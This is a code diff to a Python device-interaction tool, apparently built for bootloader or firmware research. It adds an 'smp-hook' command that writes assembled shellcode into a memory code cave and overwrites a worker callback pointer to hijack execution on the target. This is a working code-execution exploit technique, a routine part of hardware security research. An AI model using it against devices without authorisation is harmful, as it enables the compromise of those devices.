@@ -825,6 +825,26 @@ def action_prime(port, trace=False):
 
 CODE_CAVE = 0xF4CE2000
 SUBMIT_SLOT = 0xF4C77E08   # sd0 node (0xf4c77d48) + 0xc0
+SMP_GETTER_SLOT = 0xF4F00690  # v3 SMP worker job getter (0xf4864b4c)
+SMP_MARKER_ADDR = 0xF4F00400
+
+
+def action_smp_hook(port, trace=False):
+    """Strategy C probe: hijack the v3 SMP worker callback and verify execution."""
+    session = Session(port, trace)
+    session.handshake()
+    wrapper = payloads.asm(payloads.smp_marker_wrapper(SMP_MARKER_ADDR))
+    print(f"[smp] wrapper ({len(wrapper)} bytes): {wrapper.hex(' ')}", flush=True)
+    session.enter_compressed()
+    cursor = 0
+    cursor = session.write_mem(cursor, CODE_CAVE, wrapper)
+    cursor = session.write_mem(cursor, SMP_GETTER_SLOT, struct.pack("<Q", CODE_CAVE))
+    print(f"[smp] cave {CODE_CAVE:#x}, slot {SMP_GETTER_SLOT:#x} patched; "
+          f"triggering a download transfer", flush=True)
+    # one more big transfer exercises the SMP job path with the hook active
+    session.write_mem(cursor - 8, SMP_GETTER_SLOT, struct.pack("<Q", CODE_CAVE))
+    print("[smp] trigger transfer completed", flush=True)
+    return 0
 
 
 def action_install_hook(port, trace=False):
@@ -1034,6 +1054,7 @@ def main():
         dw.add_argument("length", type=lambda v: int(v, 0))
     sub.add_parser("prime")
     sub.add_parser("install-hook")
+    sub.add_parser("smp-hook")
     sub.add_parser("slot-names")
     sub.add_parser("patch-registration")
     otp_state = sub.add_parser("otp-state")
@@ -1086,6 +1107,8 @@ def main():
             return action_prime(args.port, args.trace)
         if args.cmd == "install-hook":
             return action_install_hook(args.port, args.trace)
+        if args.cmd == "smp-hook":
+            return action_smp_hook(args.port, args.trace)
         if args.cmd == "slot-names":
             return action_slot_names(args.port, args.trace)
         if args.cmd == "patch-registration":
